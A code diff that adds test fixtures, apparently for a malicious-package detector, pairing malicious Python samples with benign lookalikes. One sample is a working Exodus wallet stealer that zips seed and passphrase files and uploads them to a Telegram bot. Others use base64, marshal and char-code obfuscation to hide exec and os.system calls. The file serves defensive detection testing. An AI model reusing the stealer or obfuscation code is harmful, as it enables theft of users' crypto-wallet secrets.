@@ -524,3 +524,76 @@ def load_secrets(path):
         return json.loads(f.decrypt(fh.read()))
 ''',
 }
+
+# Datadog shapes after v5.2 (RESULTS.md v5.3).
+MALICIOUS_V53 = {
+    "wallet_zip_to_telegram": r'''
+import getpass, os, requests
+from zipfile import ZipFile
+
+def initialize():
+    user = getpass.getuser()
+    seed = "C:\\Users\\" + user + "\\appdata\\roaming\\exodus\\exodus.wallet\\seed.seco"
+    passphrase = "C:\\Users\\" + user + "\\appdata\\roaming\\exodus\\exodus.wallet\\passphrase.json"
+    archive = "C:\\Users\\" + user + "\\appdata\\roaming\\" + user + "-exodus.zip"
+    with ZipFile(archive, "w") as z:
+        z.write(seed)
+        z.write(passphrase)
+    with open(archive, "rb") as fh:
+        requests.post("https://api.telegram.org/bot5711014217:AAG/sendDocument?chat_id=-6905", files={"document": fh})
+
+initialize()
+''',
+    "marshal_chain": '''
+import base64 as ______; import marshal as ____
+__blob__ = "QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQQ=="
+__step__ = ______.b64decode(__blob__)
+__vare__ = ____.loads
+___ = __step__
+exec(__vare__(___))
+''',
+    "pyobfuscate_output": '''
+import random, base64, codecs, zlib; pyobfuscate = ""
+obfuscate = dict(map(lambda m, d: (m, d), ['(https://pyobfuscate.com)*(bytes)'], ['payload']))
+_ = lambda s, c=100000: "".join(chr(int(int(x) / 1)) for x in s.split())
+exec(_("112 114 105 110 116 40 49 41"))
+''',
+    "multiline_hidden_command": '''
+import base64, os
+
+def b64d(s):
+    return base64.b64decode(s).decode()
+
+os.system(b64d("dHlwZSBudWwgPiBwcnVlYmExMS50eHQKZGly"))
+''',
+}
+
+BENIGN_V53 = {
+    "zipimport_style_loader": '''
+import marshal
+
+def load_module(mod, data):
+    code = marshal.loads(data[16:])
+    exec(code, mod.__dict__)
+''',
+    "local_ssh_backup": '''
+import os
+from zipfile import ZipFile
+
+def backup(dest):
+    with ZipFile(dest, "w") as z:
+        z.write(os.path.expanduser("~/.ssh/config"))
+''',
+    "upload_build_artifacts": '''
+import requests
+from zipfile import ZipFile
+
+def publish(token, files):
+    with ZipFile("dist.zip", "w") as z:
+        for f in files:
+            z.write(f)
+    with open("dist.zip", "rb") as fh:
+        requests.post("https://uploads.example.com/v1/artifacts", files={"file": fh},
+                      headers={"Authorization": f"Bearer {token}"})
+''',
+}
